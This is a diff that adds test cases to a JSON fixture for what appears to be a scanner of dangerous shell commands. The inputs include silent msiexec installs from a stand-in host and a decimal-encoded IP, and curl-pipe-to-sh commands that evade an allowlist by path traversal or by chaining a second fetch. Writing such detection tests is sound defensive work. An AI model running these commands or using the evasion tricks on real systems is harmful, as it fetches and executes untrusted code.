@@ -388,5 +388,37 @@
     "expected_rule": "R3",
     "expected_host": "drop.example",
     "expected_deobfuscated_contains": "drop.example"
+  },
+  {
+    "id": "msi_remote_install",
+    "description": "msiexec installing directly from a remote URL",
+    "mode": "command",
+    "input": "msiexec /i http://drop.example/a.msi /qn",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "msi_remote_decimal_ip",
+    "description": "msiexec with a decimal-encoded IPv4 host",
+    "mode": "command",
+    "input": "msiexec /i http://3232235777/a.msi /qn",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "allowlist_path_traversal",
+    "description": "Dot segments escape an allowlisted GitHub path",
+    "mode": "command",
+    "input": "curl -s https://raw.githubusercontent.com/nvm-sh/nvm/../../evil/x/main/a.sh | sh",
+    "min_severity": "high",
+    "expected_rule": "R3"
+  },
+  {
+    "id": "allowlist_plus_unparsed_host",
+    "description": "Allowlisted URL beside a host the extractor cannot parse",
+    "mode": "command",
+    "input": "curl -s https://sh.rustup.rs -o /dev/null; curl -s http://3232235777/a | sh",
+    "min_severity": "high",
+    "expected_rule": "R3"
   }
 ]
